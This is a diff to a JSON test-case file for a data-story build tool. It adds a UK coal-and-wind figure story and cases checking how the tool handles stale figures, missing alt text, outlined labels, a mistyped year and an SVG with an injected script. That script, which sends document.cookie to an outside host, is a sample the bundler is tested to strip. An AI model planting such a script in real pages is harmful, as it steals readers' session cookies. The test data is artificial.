@@ -7,7 +7,7 @@
       "title": "Britain quit coal in twelve years",
       "source": "Our World in Data, from Ember and the Energy Institute",
       "about": "Share of UK electricity by source, 2000 to 2024",
-      "size_kb": 154.0,
+      "size_kb": 159.7,
       "scenes": 3,
       "claims": 3
     },
@@ -16,7 +16,7 @@
       "title": "China's emissions per person tripled",
       "source": "Our World in Data, from the Global Carbon Project",
       "about": "China's CO2 emissions per person, 2000 to 2023",
-      "size_kb": 126.3,
+      "size_kb": 132.0,
       "scenes": 1,
       "claims": 2
     },
@@ -25,7 +25,7 @@
       "title": "An American emits 29 times what a Nigerian does",
       "source": "Our World in Data, from the Global Carbon Project",
       "about": "CO2 emissions per person in eight countries, 2023",
-      "size_kb": 124.9,
+      "size_kb": 130.6,
       "scenes": 1,
       "claims": 2
     },
@@ -34,9 +34,18 @@
       "title": "Japan went from last to first",
       "source": "Our World in Data, from the UN and the Human Mortality Database",
       "about": "Life expectancy in the G7, 1960 and 2023",
-      "size_kb": 128.5,
+      "size_kb": 134.2,
       "scenes": 1,
       "claims": 2
+    },
+    "figure": {
+      "csv": "uk-electricity.csv",
+      "title": "Wind took coal's place",
+      "source": "Our World in Data, from Ember and the Energy Institute",
+      "about": "The UK electricity story with a matplotlib figure as an extra scene",
+      "size_kb": 178.0,
+      "scenes": 4,
+      "claims": 3
     }
   },
   "cases": [
@@ -774,6 +783,75 @@
       "said": [
         "Renders correctly: Receipts: scene 'scene-trend' should say \"tripled\" (claim 'c-trend'), but the page does not: what the reader sees is not what data.json says."
       ]
+    },
+    {
+      "id": "figure-redrawn",
+      "group": "figure",
+      "base": "figure",
+      "error": "The figure file drawn again after the HTML was built",
+      "before": "dist/story.html built with the figure as drawn",
+      "after": "the figure file drawn again afterwards (its note moved to 2014), story.html not rebuilt",
+      "needs_browser": false,
+      "verdict": "blocked",
+      "where": "dstory vet failed it",
+      "said": [
+        "Data fidelity: Scene 'scene-figure': the figure in story.html is not the one in figures/scene-figure.svg. The file changed after the story was bundled, so what readers see is not what you drew last. Re-run `dstory bundle`."
+      ]
+    },
+    {
+      "id": "figure-no-alt",
+      "group": "figure",
+      "base": "figure",
+      "error": "A figure with no alt text",
+      "before": "alt: Line chart of coal's and wind's share of UK electricity from 2000 to 2024. Coal drops to almost nothing. Wind climbs, and passes coal in 2016.",
+      "after": "alt: (none)",
+      "needs_browser": false,
+      "verdict": "blocked",
+      "where": "dstory vet failed it",
+      "said": [
+        "Accessibility & ethics (static): Scene scene-figure shows a figure but has no 'alt' text, so screen-reader users get nothing. Add scene.alt: one sentence saying what the figure shows and what to take from it."
+      ]
+    },
+    {
+      "id": "figure-with-script",
+      "group": "figure",
+      "base": "figure",
+      "error": "A figure file with a script inside",
+      "before": "the figure as matplotlib saved it",
+      "after": "the same file with an onload handler and <script>fetch(\"https://example.org/c?\" + document.cookie)</script> added",
+      "needs_browser": false,
+      "verdict": "noted",
+      "where": "built, with a note to the author",
+      "said": [
+        "bundle: Scene 'scene-figure' figure 'figures/scene-figure.svg': removed <script>. A figure is a picture: it cannot run code, embed HTML or animate.",
+        "bundle: Scene 'scene-figure' figure 'figures/scene-figure.narrow.svg': removed <script>. A figure is a picture: it cannot run code, embed HTML or animate."
+      ]
+    },
+    {
+      "id": "figure-text-as-outlines",
+      "group": "figure",
+      "base": "figure",
+      "error": "A figure whose labels are outlines, not text",
+      "before": "labels saved as text (svg.fonttype: none, which build() sets)",
+      "after": "the figure saved by hand with matplotlib's default: every label is an outline, not text",
+      "needs_browser": false,
+      "verdict": "noted",
+      "where": "built, with a note to the author",
+      "said": [
+        "Accessibility & ethics (static): Scene 'scene-figure': the figure's text is drawn as shapes, not text, so readers cannot search or select it, it keeps its own font, and no check can read it. Save the figure with its text kept: plt.rcParams[\"svg.fonttype\"] = \"none\" (build() does this when you pass the figure itself)."
+      ]
+    },
+    {
+      "id": "figure-wrong-annotation",
+      "group": "figure",
+      "base": "figure",
+      "error": "A wrong year typed into the figure itself",
+      "before": "the note inside the figure: \"2016: wind passes coal\"",
+      "after": "the note typed as \"2014: wind passes coal\" (the data and the headline say 2016)",
+      "needs_browser": false,
+      "verdict": "missed",
+      "where": "built and vetted PASS, with no note",
+      "said": []
     }
   ]
 }
